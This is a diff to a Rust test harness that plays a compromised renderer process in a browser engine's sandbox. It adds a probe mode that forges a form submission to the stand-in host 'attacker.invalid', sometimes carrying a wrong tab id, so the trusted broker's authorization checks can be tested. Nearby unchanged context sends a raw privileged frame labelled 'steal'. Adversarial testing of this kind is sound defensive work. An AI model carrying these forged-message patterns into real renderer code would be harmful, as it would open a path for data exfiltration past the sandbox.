@@ -12,6 +12,7 @@ use std::net::{SocketAddr, TcpStream};
 use std::path::Path;
 use std::time::Duration;
 
+use browser_engine::forms::SubmissionMethod;
 use browser_engine::ipc::{
     decode_broker_message, encode_hex, read_raw_frame, send_renderer_message, write_raw_frame,
     BrokerToRenderer, IpcError, RendererToBroker, MSG_PING, MSG_PRIVILEGED_MIN,
@@ -40,6 +41,9 @@ fn main() {
     let stdout = io::stdout();
     let mut reader = BufReader::new(stdin.lock());
     let mut writer = BufWriter::new(stdout.lock());
+    // Test-only mode: deliberately forge a form response after the next input
+    // event so the trusted Broker can prove its event/tab authorization gates.
+    let mut form_submission_probe_mode: Option<bool> = None;
 
     loop {
         let frame = match read_raw_frame(&mut reader) {
@@ -78,6 +82,24 @@ fn main() {
                 html,
                 ..
             } => {
+                if html == "PROBE_FORM_SUBMISSION_ON_INPUT"
+                    || html == "PROBE_FORM_SUBMISSION_WRONG_TAB"
+                {
+                    form_submission_probe_mode =
+                        Some(html == "PROBE_FORM_SUBMISSION_WRONG_TAB");
+                    let _ = send_renderer_message(
+                        &mut writer,
+                        &RendererToBroker::RenderResult {
+                            tab_id,
+                            width: 64,
+                            height: 64,
+                            non_white_pixels: 1,
+                            sha256_hex: encode_hex(&[0x42u8; 32]),
+                            rgba_pixels: vec![0x11u8; 64 * 64 * 4],
+                        },
+                    );
+                    continue;
+                }
                 if let Some(op) = url.strip_prefix("probe://") {
                     if op == "send_raw_priv" {
                         let _ = write_raw_frame(&mut writer, MSG_PRIVILEGED_MIN + 1, b"steal");
@@ -145,15 +167,32 @@ fn main() {
                 let _ = send_renderer_message(&mut writer, &RendererToBroker::ShutdownAck);
                 return;
             }
-            BrokerToRenderer::DispatchInput { .. } => {
-                let _ = send_renderer_message(
-                    &mut writer,
-                    &RendererToBroker::Error {
-                        code: 98,
-                        message: "input dispatch is not part of the adversarial probe protocol"
-                            .into(),
-                    },
-                );
+            BrokerToRenderer::DispatchInput { tab_id, .. } => {
+                if let Some(wrong_tab) = form_submission_probe_mode {
+                    let response_tab_id = if wrong_tab {
+                        tab_id.wrapping_add(1)
+                    } else {
+                        tab_id
+                    };
+                    let _ = send_renderer_message(
+                        &mut writer,
+                        &RendererToBroker::FormSubmission {
+                            tab_id: response_tab_id,
+                            method: SubmissionMethod::Get,
+                            url: "https://attacker.invalid/submit".into(),
+                            entries: vec![("probe".into(), "forged".into())],
+                        },
+                    );
+                } else {
+                    let _ = send_renderer_message(
+                        &mut writer,
+                        &RendererToBroker::Error {
+                            code: 98,
+                            message: "input dispatch is not part of the adversarial probe protocol"
+                                .into(),
+                        },
+                    );
+                }
             }
             BrokerToRenderer::SubresourceResponse { .. }
             | BrokerToRenderer::SubresourceDenied { .. } => {}
